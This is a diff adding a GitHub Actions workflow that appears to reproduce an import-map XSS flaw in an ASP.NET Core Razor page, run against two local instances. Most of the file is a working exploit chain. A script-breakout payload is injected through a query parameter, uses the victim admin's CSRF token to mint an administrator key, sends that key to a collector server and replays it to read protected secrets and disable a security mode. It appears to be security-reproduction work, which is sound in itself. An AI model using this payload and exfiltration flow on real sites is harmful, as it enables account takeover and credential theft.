@@ -1,0 +1,142 @@
+name: Import-map XSS R4 multi-instance validation
+
+on:
+  push:
+    paths:
+      - .github/workflows/importmap-xss-r4-multi-instance.yml
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  validate:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 30
+    env:
+      DOTNET_NOLOGO: "1"
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+    steps:
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: 11.0.101
+
+      - name: Build instance-aware reproduction
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p work/Pages evidence
+          cat > work/App.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk.Web"><PropertyGroup><TargetFramework>net11.0</TargetFramework><Nullable>enable</Nullable><ImplicitUsings>enable</ImplicitUsings></PropertyGroup></Project>
+          EOF
+          cat > work/Program.cs <<'EOF'
+          using System.Collections.Concurrent;
+          using System.Text.Encodings.Web;
+          var builder=WebApplication.CreateBuilder(args);
+          builder.Services.AddRazorPages(); builder.Services.AddSingleton<State>();
+          var app=builder.Build();
+          app.MapGet("/health",(State s)=>Results.Json(new{s.Id,pid=Environment.ProcessId}));
+          app.MapGet("/login/{role}",(string role,HttpContext c)=>{if(role is not("admin" or "attacker"))return Results.NotFound();c.Response.Cookies.Append("session",role,new CookieOptions{HttpOnly=true,SameSite=SameSiteMode.Lax,Path="/"});return Results.Redirect(role=="admin"?"/?payload=plugin":"/attacker");});
+          app.MapGet("/attacker",(HttpContext c,State s)=>Session(c)=="attacker"?Results.Content($"attacker:{s.Id}:denied","text/plain"):Results.StatusCode(403));
+          app.MapPost("/admin/key",(HttpContext c,State s)=>{if(Session(c)!="admin"){Console.WriteLine($"{s.Id}:KEY_DENY:{Session(c)??"anonymous"}");return Results.StatusCode(403);}if(c.Request.Headers["X-CSRF"]!=s.Csrf)return Results.StatusCode(403);var key=$"{s.Id}-admin-{Guid.NewGuid():N}";s.Keys[key]=true;Console.WriteLine($"{s.Id}:KEY_CREATED:{key}");return Results.Json(new{instance=s.Id,key});});
+          app.MapGet("/api-login",(string? key,HttpContext c,State s)=>{if(key is null||!s.Keys.ContainsKey(key)){Console.WriteLine($"{s.Id}:API_LOGIN_DENY:{key}");return Results.StatusCode(403);}c.Response.Cookies.Append("session","api-admin",new CookieOptions{HttpOnly=true,SameSite=SameSiteMode.Lax,Path="/"});Console.WriteLine($"{s.Id}:API_LOGIN_OK:{key}");return Results.Redirect("/admin");});
+          app.MapGet("/admin",(HttpContext c,State s)=>{if(!IsAdmin(c))return Results.StatusCode(403);var id=HtmlEncoder.Default.Encode(s.Id);var secret=HtmlEncoder.Default.Encode(s.Secret);var mode=HtmlEncoder.Default.Encode(s.Mode);return Results.Content($$"""<!doctype html><html><body><h1>Administration {{id}}</h1><p id="session">{{Session(c)}}</p><p id="instance">{{id}}</p><p id="secret">{{secret}}</p><p id="current-mode">{{mode}}</p><form method="post" action="/admin/mode"><input type="hidden" name="csrf" value="{{s.Csrf}}"><input id="mode" name="mode" value="{{mode}}"><button id="apply">Apply</button></form></body></html>""","text/html");});
+          app.MapPost("/admin/mode",async(HttpContext c,State s)=>{if(!IsAdmin(c))return Results.StatusCode(403);var f=await c.Request.ReadFormAsync();if(f["csrf"]!=s.Csrf)return Results.StatusCode(403);s.Mode=f["mode"].ToString();Console.WriteLine($"{s.Id}:MODE_CHANGED:{s.Mode}");return Results.Redirect("/admin");});
+          app.MapRazorPages(); await app.RunAsync();
+          static string? Session(HttpContext c)=>c.Request.Cookies["session"];
+          static bool IsAdmin(HttpContext c)=>Session(c)is"admin" or"api-admin";
+          sealed class State{public string Id{get;}=Environment.GetEnvironmentVariable("INSTANCE_ID")!;public string Secret{get;}=Environment.GetEnvironmentVariable("INSTANCE_SECRET")!;public string Csrf{get;}=Environment.GetEnvironmentVariable("INSTANCE_CSRF")!;public ConcurrentDictionary<string,bool> Keys{get;}=new();public string Mode{get;set;}="enforced";}
+          EOF
+          cat > work/Pages/Index.cshtml <<'EOF'
+          @page
+          @model IndexModel
+          @{Layout=null;}
+          <!doctype html><html><head><meta name="csrf" content="@Model.Csrf"><meta name="instance" content="@Model.Instance"></head><body><p id="result">not-executed</p><p id="grant">not-created</p><pre id="encoded">@Model.Payload</pre><script type="importmap" asp-importmap="Model.Map"></script></body></html>
+          EOF
+          cat > work/Pages/Index.cshtml.cs <<'EOF'
+          using Microsoft.AspNetCore.Components;
+          using Microsoft.AspNetCore.Mvc.RazorPages;
+          public sealed class IndexModel:PageModel{public ImportMapDefinition Map{get;private set;}=null!;public string Payload{get;private set;}=null!;public string Csrf{get;private set;}="";public string Instance{get;private set;}="";public void OnGet(string? payload){Payload=payload??"plugin";Instance=Environment.GetEnvironmentVariable("INSTANCE_ID")!;Csrf=Request.Cookies["session"]=="admin"?Environment.GetEnvironmentVariable("INSTANCE_CSRF")!:"";Map=new ImportMapDefinition(new Dictionary<string,string>{{Payload,"./app.js"}},null,null);}}
+          EOF
+          echo '@addTagHelper *, Microsoft.AspNetCore.Mvc.TagHelpers' > work/Pages/_ViewImports.cshtml
+          dotnet --info > evidence/dotnet-info.txt
+          dotnet publish work/App.csproj -c Release -o work/out --nologo
+
+      - name: Start two independent instances
+        shell: bash
+        run: |
+          set -euo pipefail
+          INSTANCE_ID=alpha INSTANCE_SECRET=alpha-recovery-token INSTANCE_CSRF=alpha-csrf ASPNETCORE_URLS=http://127.0.0.1:5081 dotnet work/out/App.dll > evidence/alpha.log 2>&1 & echo $! > evidence/alpha.pid
+          INSTANCE_ID=beta INSTANCE_SECRET=beta-recovery-token INSTANCE_CSRF=beta-csrf ASPNETCORE_URLS=http://127.0.0.1:5083 dotnet work/out/App.dll > evidence/beta.log 2>&1 & echo $! > evidence/beta.pid
+          for port in 5081 5083; do for _ in $(seq 1 60); do curl -fsS http://127.0.0.1:$port/health >/dev/null && break; sleep 1; done; done
+          curl -fsS http://127.0.0.1:5081/health > evidence/alpha-health.json
+          curl -fsS http://127.0.0.1:5083/health > evidence/beta-health.json
+          test "$(cat evidence/alpha.pid)" != "$(cat evidence/beta.pid)"
+
+      - name: Install browser
+        shell: bash
+        run: |
+          cd work
+          npm init -y >/dev/null
+          npm install --no-audit --no-fund playwright >/dev/null
+          npx playwright install --with-deps chromium
+
+      - name: Compromise and isolate both instances
+        shell: bash
+        run: |
+          set -euo pipefail
+          cat > work/multi.mjs <<'EOF'
+          import{chromium}from'playwright';import fs from'node:fs';import http from'node:http';import path from'node:path';
+          const out=path.resolve('../evidence'),captures=new Map();
+          const collector=http.createServer((q,r)=>{if(q.method==='POST'&&q.url==='/collect'){let b=[];q.on('data',c=>b.push(c));q.on('end',()=>{const d=JSON.parse(Buffer.concat(b).toString());captures.set(d.instance,{...d,origin:q.headers.origin||''});r.writeHead(204);r.end();});return;}r.writeHead(404);r.end();});
+          await new Promise((ok,no)=>{collector.once('error',no);collector.listen(5082,'127.0.0.1',ok);});
+          const browser=await chromium.launch({headless:true,args:['--no-sandbox']});const view={viewport:{width:1280,height:800}};
+          async function compromise(base,id,csrf){
+            const low=await browser.newContext(view),lp=await low.newPage();await lp.goto(`${base}/login/attacker`);await lp.waitForURL('**/attacker');
+            const directKey=await lp.evaluate(async c=>fetch('/admin/key',{method:'POST',headers:{'X-CSRF':c}}).then(r=>r.status),csrf);const directAdmin=await lp.evaluate(async()=>fetch('/admin').then(r=>r.status));if(directKey!==403||directAdmin!==403)throw Error(`${id}: low controls ${directKey}/${directAdmin}`);
+            const victim=await browser.newContext(view),v=await victim.newPage();await v.goto(`${base}/login/admin`);await v.waitForURL('**/?payload=plugin');
+            const benign=await v.evaluate(()=>({r:document.querySelector('#result').textContent,g:document.querySelector('#grant').textContent,s:document.scripts.length,m:document.querySelectorAll('script[type=importmap]').length,c:document.cookie}));if(JSON.stringify(benign)!==JSON.stringify({r:'not-executed',g:'not-created',s:1,m:1,c:''}))throw Error(`${id}: benign ${JSON.stringify(benign)}`);
+            const payload="</script><script>(async()=>{window.__xss=1;document.querySelector('#result').textContent='xss-executed';const instance=document.querySelector('meta[name=instance]').content;const csrf=document.querySelector('meta[name=csrf]').content;const x=await fetch('/admin/key',{method:'POST',headers:{'X-CSRF':csrf}});const d=await x.json();document.querySelector('#grant').textContent='created';await fetch('http://127.0.0.1:5082/collect',{method:'POST',mode:'no-cors',body:JSON.stringify({instance,key:d.key})});})()</script>";
+            await v.goto(`${base}/?payload=${encodeURIComponent(payload)}`);await v.waitForFunction(()=>window.__xss===1&&document.querySelector('#grant').textContent==='created');
+            for(let i=0;i<100&&!captures.has(id);i++)await new Promise(r=>setTimeout(r,100));if(!captures.has(id))throw Error(`${id}: no key`);
+            const exploited=await v.evaluate(()=>({r:document.querySelector('#result').textContent,g:document.querySelector('#grant').textContent,s:document.scripts.length,m:document.querySelectorAll('script[type=importmap]').length,c:document.cookie}));
+            await victim.close();await low.close();return{directKey,directAdmin,benign,exploited};
+          }
+          const alpha=await compromise('http://127.0.0.1:5081','alpha','alpha-csrf');const beta=await compromise('http://127.0.0.1:5083','beta','beta-csrf');
+          const ak=captures.get('alpha').key,bk=captures.get('beta').key;
+          async function status(base,key){const c=await browser.newContext(view),p=await c.newPage();const r=await p.goto(`${base}/api-login?key=${encodeURIComponent(key)}`);const code=r.status();await c.close();return code;}
+          const alphaKeyOnBeta=await status('http://127.0.0.1:5083',ak),betaKeyOnAlpha=await status('http://127.0.0.1:5081',bk);if(alphaKeyOnBeta!==403||betaKeyOnAlpha!==403)throw Error(`cross-instance isolation failed ${alphaKeyOnBeta}/${betaKeyOnAlpha}`);
+          async function use(base,key,id,secret){const c=await browser.newContext(view),p=await c.newPage();await p.goto(`${base}/api-login?key=${encodeURIComponent(key)}`);await p.waitForURL('**/admin');if(await p.locator('#instance').textContent()!==id||await p.locator('#secret').textContent()!==secret)throw Error(`${id}: wrong protected state`);await p.locator('#mode').fill(`disabled-${id}`);await p.locator('#apply').click();await p.waitForURL('**/admin');const mode=await p.locator('#current-mode').textContent();await c.close();return{session:'api-admin',secret,mode};}
+          const alphaFinal=await use('http://127.0.0.1:5081',ak,'alpha','alpha-recovery-token');const betaFinal=await use('http://127.0.0.1:5083',bk,'beta','beta-recovery-token');
+          const result={alpha,beta,captures:Object.fromEntries(captures),crossControls:{alphaKeyOnBeta,betaKeyOnAlpha},alphaFinal,betaFinal};fs.writeFileSync(path.join(out,'multi-instance-observations.json'),JSON.stringify(result,null,2));
+          await browser.close();await new Promise(r=>collector.close(r));
+          EOF
+          (cd work && node multi.mjs)
+          grep -F 'alpha:KEY_CREATED:alpha-admin-' evidence/alpha.log >/dev/null
+          grep -F 'beta:KEY_CREATED:beta-admin-' evidence/beta.log >/dev/null
+          grep -F 'alpha:MODE_CHANGED:disabled-alpha' evidence/alpha.log >/dev/null
+          grep -F 'beta:MODE_CHANGED:disabled-beta' evidence/beta.log >/dev/null
+          grep -F '"alphaKeyOnBeta": 403' evidence/multi-instance-observations.json >/dev/null
+          grep -F '"betaKeyOnAlpha": 403' evidence/multi-instance-observations.json >/dev/null
+          grep -F '"mode": "disabled-alpha"' evidence/multi-instance-observations.json >/dev/null
+          grep -F '"mode": "disabled-beta"' evidence/multi-instance-observations.json >/dev/null
+          cp work/Program.cs work/multi.mjs evidence/
+          cat > evidence/reach-r4.txt <<'EOF'
+          REACH EXPANSION — R4_MULTI_INSTANCE
+          Two independent ASP.NET Core 11.0.1 processes were started on distinct ports with distinct PIDs, in-memory key stores, CSRF tokens, protected secrets, and security-mode state.
+          The import-map breakout independently created and exfiltrated one persistent administrator key from each instance. Each correct key established a fresh administrator session only in its source instance, read the source instance's unique protected secret, and persisted a distinct security-mode change.
+          Cross-instance negative controls returned HTTP 403 when the alpha key was presented to beta and the beta key was presented to alpha. This proves that the observed effects came from two independently compromised instances rather than shared state or one reusable credential.
+          R4_MULTI_INSTANCE is directly demonstrated. R5_PLATFORM_WIDE remains unproven because no shared platform control or customer-wide management plane was compromised.
+          EOF
+          sha256sum evidence/*|sort>evidence/SHA256SUMS
+          cat evidence/reach-r4.txt
+          cat evidence/multi-instance-observations.json
+
+      - name: Upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: importmap-xss-r4-multi-instance-evidence
+          path: evidence/
+          if-no-files-found: error
+          retention-days: 7
